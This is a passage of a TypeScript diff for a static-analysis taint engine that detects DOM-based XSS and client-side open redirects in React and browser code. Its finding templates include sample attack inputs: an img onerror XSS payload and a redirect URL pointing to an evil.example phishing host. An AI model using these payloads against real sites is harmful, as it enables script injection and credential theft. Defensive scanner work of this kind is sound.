+                  sinkKey: `dom-xss:dangerouslySetInnerHTML:line:${line}`,
+                  title: 'DOM-Based XSS: Untrusted Input Flows into `dangerouslySetInnerHTML`',
+                  description: `Untrusted data (${tainted.sourceLabel}) flows into React \`dangerouslySetInnerHTML\` without HTML sanitization.`,
+                  vulnerabilityCategory: 'DOM-Based Cross-Site Scripting (XSS)',
+                  cweId: 'CWE-79',
+                  owaspCategory: 'A03:2021 Injection',
+                  severity: 'High',
+                  confidence: 'High',
+                  verificationStatus: 'Strong Evidence',
+                  verificationRationale: `Bounded inter-procedural taint trace confirmed flow from \`${tainted.sourceLabel}\` (${tainted.sourceFile}:${tainted.sourceLine}) into \`dangerouslySetInnerHTML\` without \`DOMPurify.sanitize()\`.`,
+                  engine: 'Layer 3 — Bounded Inter-Procedural Taint Engine',
+                  file: curFile.path,
+                  line,
+                  column: col,
+                  evidence: buildCodeEvidence(curFile, line, 'Layer 3 — Bounded Inter-Procedural Taint Engine', { column: col }),
+                  taintPath: makeFinalSteps(tainted, 'React dangerouslySetInnerHTML sink', curFile, line, nodeText(curCode, n)),
+                  perspectives: getRulePerspectives('TAINT-DOM-XSS'),
+                  userFriendlyExplanation:
+                    `Untrusted data from \`${tainted.sourceLabel}\` is rendered as raw HTML inside \`dangerouslySetInnerHTML\`, bypassing React’s XSS escaping.`,
+                  technicalExplanation:
+                    'Tainted markup reaching `dangerouslySetInnerHTML` without DOMPurify sanitization executes arbitrary JavaScript in the origin.',
+                  attackScenario: 'An attacker injects `<img src=x onerror=alert(document.domain)>` through the traced source.',
+                  potentialImpact: 'Client-side XSS, session hijacking, and unauthorized user actions.',
+                  recommendedRemediation: 'Render as normal JSX text `{value}` or sanitize with `DOMPurify.sanitize(value)`.',
+                  verificationMethod: 'Verify XSS payloads in the traced source are escaped or sanitized.',
+                  references: [{ standard: 'CWE', id: 'CWE-79', label: 'Cross-site Scripting (XSS)' }],
+                  affectedComponents: ['React Component'],
+                });
+              }
+            }
+          }
+        });
+      };
+
+      const processAssignment = (node: AstNode, curEnv: TaintEnv) => {
+        const left = node.left as AstNode | undefined;
+        const right = node.right as AstNode | undefined;
+        if (!left || !right) return;
+        const rightEval = evaluateExpr(right, curEnv);
+        const line = nodeLine(node);
+        const col = nodeCol(node);
+        const snippet = nodeText(curCode, node).slice(0, 140);
+
+        // 1. Check DOM sinks on left-hand side (`el.innerHTML = right`, `el.outerHTML = right`, `window.location.href = right`)
+        if (isFrontendCtx && left.type === 'MemberExpression') {
+          const prop = getMemberName(left);
+          const objText = nodeText(curCode, left.object as AstNode);
+
+          if ((prop === 'innerHTML' || prop === 'outerHTML') && isUnsanitizedFor(rightEval.value, 'html')) {
+            const tv = rightEval.value;
+            emitOnce({
+              ruleId: 'TAINT-DOM-XSS',
+              vulnFamily: 'dom-xss',
+              sinkKey: `dom-xss:${prop}:line:${line}`,
+              title: `DOM-Based XSS: Untrusted Input Flows into \`${prop}\``,
+              description: `Untrusted data (${tv.sourceLabel}) is assigned directly to DOM \`${prop}\` without HTML sanitization.`,
+              vulnerabilityCategory: 'DOM-Based Cross-Site Scripting (XSS)',
+              cweId: 'CWE-79',
+              owaspCategory: 'A03:2021 Injection',
+              severity: 'High',
+              confidence: 'High',
+              verificationStatus: 'Strong Evidence',
+              verificationRationale: `Bounded inter-procedural taint trace confirmed untrusted source \`${tv.sourceLabel}\` (${tv.sourceFile}:${tv.sourceLine}) reaching \`${prop}\` without \`DOMPurify.sanitize()\`.`,
+              engine: 'Layer 3 — Bounded Inter-Procedural Taint Engine',
+              file: curFile.path,
+              line,
+              column: col,
+              evidence: buildCodeEvidence(curFile, line, 'Layer 3 — Bounded Inter-Procedural Taint Engine', { column: col }),
+              taintPath: makeFinalSteps(tv, `DOM HTML sink (${prop})`, curFile, line, snippet),
+              perspectives: getRulePerspectives('TAINT-DOM-XSS'),
+              userFriendlyExplanation:
+                `Untrusted data from \`${tv.sourceLabel}\` is written into \`${prop}\`, which parses raw HTML and executes injected JavaScript in the user’s browser.`,
+              technicalExplanation:
+                `Tainted input flows into \`${prop}\` without passing through DOMPurify or equivalent HTML sanitization.`,
+              attackScenario: 'An attacker supplies `<img src=x onerror=alert(document.domain)>` through URL parameters, postMessage, or API data.',
+              potentialImpact: 'Client-side XSS, credential theft, and unauthorized browser actions.',
+              recommendedRemediation: 'Use `element.textContent` for plain text, or sanitize HTML with `DOMPurify.sanitize()`.',
+              verificationMethod: 'Supply `<img src=x onerror=alert(1)>` and confirm no script executes.',
+              references: [{ standard: 'CWE', id: 'CWE-79', label: 'Cross-site Scripting (XSS)' }],
+              affectedComponents: ['Browser DOM Sink'],
+            });
+          }
+
+          if (prop === 'href' && /(?:^|\.)location$/.test(objText) && isUnsanitizedFor(rightEval.value, 'redirect')) {
+            const tv = rightEval.value;
+            emitOnce({
+              ruleId: 'TAINT-OPEN-REDIRECT',
+              vulnFamily: 'open-redirect',
+              sinkKey: `redirect:location.href:line:${line}`,
+              title: 'Client-Side Open Redirect via `window.location.href`',
+              description: `Untrusted client-side value (${tv.sourceLabel}) directly controls browser redirection via \`${objText}.href\`.`,
+              vulnerabilityCategory: 'Open Redirect',
+              cweId: 'CWE-601',
+              owaspCategory: 'A01:2021 Broken Access Control',
+              severity: 'Medium',
+              confidence: 'High',
+              verificationStatus: 'Strong Evidence',
+              verificationRationale: `Taint trace confirmed \`${tv.sourceLabel}\` flowing into \`${objText}.href\` without relative-path or origin allowlist validation.`,
+              engine: 'Layer 3 — Bounded Inter-Procedural Taint Engine',
+              file: curFile.path,
+              line,
+              column: col,
+              evidence: buildCodeEvidence(curFile, line, 'Layer 3 — Bounded Inter-Procedural Taint Engine', { column: col }),
+              taintPath: makeFinalSteps(tv, `Browser navigation sink (${objText}.href)`, curFile, line, snippet),
+              perspectives: getRulePerspectives('TAINT-OPEN-REDIRECT'),
+              userFriendlyExplanation:
+                'Your frontend redirects users to an address taken from untrusted input without verifying it stays on your site.',
+              technicalExplanation:
+                'Unvalidated client-side redirects allow phishing redirects or `javascript:` URL execution.',
+              attackScenario: 'An attacker distributes `?redirect=https://evil.example/login` to capture credentials.',
+              potentialImpact: 'Phishing and credential theft.',
+              recommendedRemediation: 'Verify redirect targets start with a single `/` and do not begin with `//`, or validate against an origin allowlist.',
+              verificationMethod: 'Test `?redirect=https://example.org` and confirm it is rejected.',
+              references: [{ standard: 'CWE', id: 'CWE-601', label: 'URL Redirection to Untrusted Site' }],
+              affectedComponents: ['Client Navigation'],
+            });
+          }
+        }
+
+        // 2. Propagate or clear variable taint on AssignmentExpression (`x = expr`, `x += expr`, `obj.prop = expr`)
+        if (left.type === 'Identifier' && typeof left.name === 'string') {
+          const varName = left.name;
+          if (node.operator === '+=') {
+            if (rightEval.value) {
+              curEnv.vars.set(
+                varName,
+                appendStep(rightEval.value, {
+                  role: 'propagator',
+                  label: `Appended to variable "${varName}"`,
+                  file: curFile.path,
+                  line,
+                  snippet,
+                }),
+              );
+            }
+          } else {
+            // Simple reassignment `x = expr`: overwrites previous taint (clears if clean!)
+            if (rightEval.value) {
+              curEnv.vars.set(
+                varName,
+                appendStep(rightEval.value, {
+                  role: 'propagator',
+                  label: `Assigned to variable "${varName}"`,
+                  file: curFile.path,
+                  line,
+                  snippet,
+                }),
+              );
+            } else {
+              curEnv.vars.delete(varName);
+            }
+            if (rightEval.props && rightEval.props.size > 0) {
+              curEnv.props.set(varName, rightEval.props);
+            } else {
+              curEnv.props.delete(varName);
+            }
+          }
+        } else if (left.type === 'MemberExpression') {
+          const obj = left.object as AstNode | undefined;
+          const propName = getMemberName(left);
+          if (obj?.type === 'Identifier' && typeof obj.name === 'string' && propName) {
+            let pMap = curEnv.props.get(obj.name);
+            if (!pMap) {
+              pMap = new Map();
+              curEnv.props.set(obj.name, pMap);
+            }
+            if (rightEval.value) {
+              pMap.set(
+                propName,
+                appendStep(rightEval.value, {
+                  role: 'propagator',
+                  label: `Assigned to property "${obj.name}.${propName}"`,
+                  file: curFile.path,
+                  line,
+                  snippet,
+                }),
+              );
+            } else if (node.operator === '=') {
+              pMap.delete(propName);
+            }
+          }
+        }
+      };
+
+      const bindPattern = (
+        pattern: AstNode | undefined,
+        evalRes: EvalResult,
+        curEnv: TaintEnv,
+        line: number,
+        snippet: string,
+      ) => {
+        if (!pattern) return;
+        if (pattern.type === 'Identifier' && typeof pattern.name === 'string') {
+          if (evalRes.value) {
+            curEnv.vars.set(
+              pattern.name,
+              appendStep(evalRes.value, {
+                role: 'propagator',
+                label: `Assigned to "${pattern.name}"`,
+                file: curFile.path,
+                line,
+                snippet,
+              }),
+            );
+          } else {
+            curEnv.vars.delete(pattern.name);
+          }
+          if (evalRes.props && evalRes.props.size > 0) {
+            curEnv.props.set(pattern.name, evalRes.props);
+          } else {
+            curEnv.props.delete(pattern.name);
+          }
+        } else if (pattern.type === 'ObjectPattern') {
+          for (const p of (pattern.properties as AstNode[] | undefined) || []) {
+            if (p.type === 'RestElement') {
+              const arg = p.argument as AstNode | undefined;
+              if (arg?.type === 'Identifier' && typeof arg.name === 'string') {
+                if (evalRes.value) curEnv.vars.set(arg.name, cloneTaint(evalRes.value));
+                if (evalRes.props) curEnv.props.set(arg.name, evalRes.props);
+              }
+            } else if (p.type === 'ObjectProperty') {
+              const keyName = String((p.key as AstNode | undefined)?.name || getStringValue(p.key as AstNode) || '');
+              const valNode = p.value as AstNode | undefined;
+              const targetPattern =
+                valNode?.type === 'AssignmentPattern' ? (valNode.left as AstNode) : valNode;
+              if (!keyName || !targetPattern) continue;
+
+              // Field-sensitive destructuring: if source is an object with tracked properties, ONLY taint matching keys!
+              if (evalRes.props && !evalRes.value) {
+                if (evalRes.props.has(keyName)) {
+                  bindPattern(targetPattern, { value: cloneTaint(evalRes.props.get(keyName)!) }, curEnv, line, snippet);
+                } else {
+                  bindPattern(targetPattern, { value: null }, curEnv, line, snippet);
+                }
+              } else if (evalRes.value) {
+                bindPattern(
+                  targetPattern,
+                  {
+                    value: appendStep(evalRes.value, {
+                      role: 'propagator',
+                      label: `Destructured property "${keyName}"`,
+                      file: curFile.path,
+                      line,
+                      snippet,
+                    }),
+                  },
+                  curEnv,
+                  line,
+                  snippet,
+                );
+              }
+            }
+          }
+        } else if (pattern.type === 'ArrayPattern') {
+          for (const el of (pattern.elements as (AstNode | null)[] | undefined) || []) {
+            if (!el) continue;
+            bindPattern(el, evalRes, curEnv, line, snippet);
+          }
+        }
+      };
+
+      const processStatements = (stmts: AstNode[], curEnv: TaintEnv) => {
+        for (const stmt of stmts) {
+          if (!stmt || typeof stmt !== 'object') continue;
+
+          if (stmt.type === 'VariableDeclaration') {
+            for (const decl of (stmt.declarations as AstNode[] | undefined) || []) {
+              const id = decl.id as AstNode | undefined;
+              const init = decl.init as AstNode | undefined;
+              if (!init) continue;
+
+              // Track `const rel = path.relative(baseDir, resolvedPath)` for Task G boundary checks
+              const initCallee = init.callee as AstNode | undefined;
+              if (
+                id?.type === 'Identifier' &&
+                typeof id.name === 'string' &&
+                init.type === 'CallExpression' &&
+                initCallee?.type === 'MemberExpression' &&
+                getMemberName(initCallee) === 'relative' &&
+                Array.isArray(init.arguments) &&
+                init.arguments.length >= 2 &&
+                (init.arguments[1] as AstNode).type === 'Identifier'
+              ) {
+                curEnv.relativePathOf.set(id.name, String((init.arguments[1] as AstNode).name));
+              }
+
+              const evalRes = evaluateExpr(init, curEnv);
+              bindPattern(id, evalRes, curEnv, nodeLine(decl), nodeText(curCode, decl).slice(0, 140));
+            }
+          } else if (stmt.type === 'ExpressionStatement') {
+            const expr = stmt.expression as AstNode | undefined;
+            if (expr?.type === 'AssignmentExpression') {
+              processAssignment(expr, curEnv);
+            } else if (expr) {
+              evaluateExpr(expr, curEnv);
+            }
+          } else if (stmt.type === 'IfStatement') {
+            const test = stmt.test as AstNode | undefined;
+            const consequent = stmt.consequent as AstNode | undefined;
+            const alternate = stmt.alternate as AstNode | undefined;
+            const guards = extractGuardFromCondition(curCode, test, curEnv);
+
+            const consEnv = cloneEnv(curEnv);
+            const altEnv = cloneEnv(curEnv);
+
+            for (const g of guards) {
+              if (!g.negated) {
+                applyGuardToEnv(consEnv, g);
+              } else {
+                applyGuardToEnv(altEnv, g);
+              }
+            }
+
+            if (consequent) {
+              processStatements(
+                consequent.type === 'BlockStatement'
+                  ? ((consequent.body as AstNode[] | undefined) || [])
+                  : [consequent],
+                consEnv,
+              );
+            }
+            if (alternate) {
+              processStatements(
+                alternate.type === 'BlockStatement'
+                  ? ((alternate.body as AstNode[] | undefined) || [])
+                  : [alternate],
+                altEnv,
+              );
+            }
+
+            // Early-return / throw guard: `if (!safe.startsWith(base + path.sep)) return res.status(403).end();`
+            // Applies guard to the REMAINDER of the current block!
+            if (stmtAlwaysExits(consequent)) {
+              for (const g of guards) {
+                if (g.negated) {
+                  applyGuardToEnv(curEnv, g);
+                }
+              }
+            } else if (stmtAlwaysExits(alternate)) {
+              for (const g of guards) {
+                if (!g.negated) {
+                  applyGuardToEnv(curEnv, g);
+                }
+              }
+            }
+          } else if (stmt.type === 'BlockStatement') {
+            processStatements((stmt.body as AstNode[] | undefined) || [], curEnv);
+          } else if (stmt.type === 'TryStatement') {
+            if (stmt.block) {
+              processStatements(((stmt.block as AstNode).body as AstNode[] | undefined) || [], curEnv);
+            }
+            const handler = stmt.handler as AstNode | undefined;
+            if (handler?.body) {
+              processStatements(((handler.body as AstNode).body as AstNode[] | undefined) || [], cloneEnv(curEnv));
+            }
+            if (stmt.finalizer) {
+              processStatements(((stmt.finalizer as AstNode).body as AstNode[] | undefined) || [], curEnv);
+            }
+          } else if (
+            stmt.type === 'ForStatement' ||
+            stmt.type === 'ForOfStatement' ||
+            stmt.type === 'ForInStatement' ||
+            stmt.type === 'WhileStatement'
+          ) {
+            const loopBody = stmt.body as AstNode | undefined;
+            if (loopBody) {
+              processStatements(
+                loopBody.type === 'BlockStatement' ? ((loopBody.body as AstNode[] | undefined) || []) : [loopBody],
+                curEnv,
+              );
+            }
+          } else if (stmt.type === 'ReturnStatement') {
+            const arg = stmt.argument as AstNode | undefined;
+            if (arg) {
+              const retEval = evaluateExpr(arg, curEnv);
+              if (retEval.value || (retEval.props && retEval.props.size > 0)) {
+                returnResult = retEval;
+              }
+              checkJsxSinksInNode(arg, curEnv);
+            }
+          } else if (stmt.type === 'SwitchStatement') {
+            for (const c of (stmt.cases as AstNode[] | undefined) || []) {
+              processStatements((c.consequent as AstNode[] | undefined) || [], cloneEnv(curEnv));
+            }
+          }
+
+          // Also scan inline JSX expressions in statements (e.g. `const el = <div dangerouslySetInnerHTML={{ __html: x }} />`)
+          if (isFrontendCtx && stmt.type !== 'ReturnStatement') {
+            checkJsxSinksInNode(stmt, curEnv);
+          }
+        }
+      };
+
+      if (bodyNode.type === 'BlockStatement') {
+        processStatements((bodyNode.body as AstNode[] | undefined) || [], env);
+      } else {
+        // Expression-bodied arrow function: `const f = (x) => x.trim()`
+        const ev = evaluateExpr(bodyNode, env);
+        if (ev.value || (ev.props && ev.props.size > 0)) {
+          returnResult = ev;
+        }
+        checkJsxSinksInNode(bodyNode, env);
+      }
+
+      return returnResult;
+    };
+
+    // Analyze every route handler, event listener, React component, and top-level function in this module
+    walkAst(mod.ast, (node) => {
+      if (
+        node.type === 'FunctionDeclaration' ||
+        node.type === 'FunctionExpression' ||
+        node.type === 'ArrowFunctionExpression' ||
+        node.type === 'ObjectMethod' ||
+        node.type === 'ClassMethod'
+      ) {
+        const body = node.body as AstNode | undefined;
+        if (!body) return;
+
+        // Seed React component props or event parameters if appropriate
+        const scopeEnv = createEmptyEnv();
+        const fnId = (node.id as AstNode | undefined)?.name
+          ? `${file.path}::${String((node.id as AstNode).name)}`
+          : `${file.path}::anon@${nodeLine(node)}`;
+
+        analyzeBody(mod, body, scopeEnv, 0, new Set([fnId]), allowFrontend, allowBackend);
+      }
+    });
+
+    // Also analyze top-level module statements (e.g., standalone frontend scripts outside functions)
+    const program = mod.ast.program as AstNode | undefined;
+    const topStmts = ((program?.body as AstNode[] | undefined) || []).filter(
+      (s) =>
+        s.type !== 'FunctionDeclaration' &&
+        s.type !== 'ClassDeclaration' &&
+        s.type !== 'ImportDeclaration',
+    );
+    if (topStmts.length > 0) {
+      const topBlock: AstNode = { type: 'BlockStatement', body: topStmts };
+      analyzeBody(mod, topBlock, createEmptyEnv(), 0, new Set([`${file.path}::<module>`]), allowFrontend, allowBackend);
+    }
+  };
+
+  for (const mod of graph.allModules) {
+    analyzeModule(mod);
+  }
+
+  return { detections, filesAnalyzed };
+}
